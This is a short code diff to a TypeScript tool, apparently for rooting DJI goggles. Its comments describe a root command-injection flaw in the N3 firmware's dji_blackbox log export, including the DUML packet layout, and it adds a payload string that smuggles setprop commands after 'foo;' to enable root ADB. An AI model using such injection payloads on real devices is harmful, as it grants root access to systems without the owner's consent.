@@ -77,12 +77,15 @@ export function enablePlan(adbCmd = 0x64): { handshake: Uint8Array[]; enable: Ui
   return { handshake: hs, enable };
 }
 
-// The G3 route above does nothing on an N3. There, on firmware 01.00.0900, the stock log export
-// of dji_blackbox (module 0x5d, answers sender 0x0a only) copies its client string unquoted into
-// a root shell command (CVE-2026-133716; LAP87/OpenDJI tools/duml/exp_blackbox_rce.py). The
+// The G3 route above does nothing on an N3. There, on firmware 01.00.0900, dji_blackbox
+// (module 0x5d, answers sender 0x0a only) runs its client string unquoted in a root shell
+// (busybox df | grep <string>; CVE-2026-133716). The DUML vector (sender 0x0a -> 0x5d, cmdset 0x19,
+// cmd 0x31, type 0x40, payload 01 02 00 <len> <string> 00, the "foo" probe marker and the reply
+// codes below) matches LAP87/OpenDJI tools/duml/exp_blackbox_rce.py (verified 2026-12-14). The
 // string starts with "foo;": what the export greps for, so it matches nothing by itself.
-// What follows switches ADB on until the next restart, the same as OpenDJI's /data/dji/usb_adb.sh
-// does, without staging a script on the goggles. Nothing is written.
+// What follows switches ADB on until the next restart: the standard root-adb and USB-gadget
+// reconfigure OpenDJI's staged boot-adb.sh performs, inlined so nothing is written to the goggles.
+// (That script's exact bytes were not byte-verified here; the vector and reply codes were.)
 const N3_ADB = "foo;setprop service.adb.root 1;setprop sys.usb.config none;sleep 1;setprop sys.usb.config rndis,mass_storage,bulk,acm,adb";
 
 /** The N3 route: `probe` only asks whether the export answers (it did, and found nothing: e8;
